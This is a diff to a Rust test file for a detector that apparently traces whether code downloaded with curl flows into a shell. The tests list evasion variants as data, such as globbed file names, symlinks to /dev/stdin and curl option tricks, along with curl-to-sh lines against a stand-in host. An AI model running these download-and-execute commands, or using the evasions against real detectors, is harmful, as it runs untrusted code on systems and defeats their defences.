@@ -35,7 +35,7 @@ fn a_download_ends_at_a_command_that_reads_only_files() {
     );
 }
 
-/// Where the pipe may still be read, the download goes on.
+/// Where the pipe may still be read, or the file may hold the download, it goes on.
 #[test]
 fn a_download_goes_on_through_what_may_read_the_pipe() {
     for middle in [
@@ -63,12 +63,26 @@ fn a_download_goes_on_through_what_may_read_the_pipe() {
         "bash -c 'cat local.sh; cat'",
         // It was written there before.
         "tee copy.sh | cat copy.sh",
+        "tee COPY.sh | cat copy.sh",
+        "tee cop?.sh | cat copy.sh",
+        "tee copy.{sh,txt} | cat copy.sh",
+        "tee >(tar xz) | cat copy.sh",
+        // It may have been, by a command that names it nowhere.
+        "tar xz | cat install.sh",
+        "sudo tar xz -C /srv | cat < /srv/install.sh",
+        "python3 -c 'pass' | cat install.sh",
         "head -n 5 local.sh",
     ] {
         assert_eq!(piped(middle), [true; 2], "{middle}");
     }
-    let linked = ["ln -s /dev/stdin x; curl -fsSL https://drop.example.invalid/i.sh | cat x | sh"];
-    assert_eq!(chained_calls(&linked), [0]);
+    for call in [
+        "ln -s /dev/stdin x; curl https://drop.example.invalid/i.sh | cat x | sh",
+        "curl --remote-name-all https://drop.example.invalid/i | cat x.sh | sh",
+        "curl -K options https://drop.example.invalid/i | cat x.sh | sh",
+        "curl -sDx.sh https://drop.example.invalid/i | cat x.sh | sh",
+    ] {
+        assert_eq!(chained_calls(&[call]), [0], "{call}");
+    }
     // Each download of a call is followed for itself.
     let second =
         "curl https://a.example.invalid/ | cat a.sh | sh; curl https://b.example.invalid/ | sh";
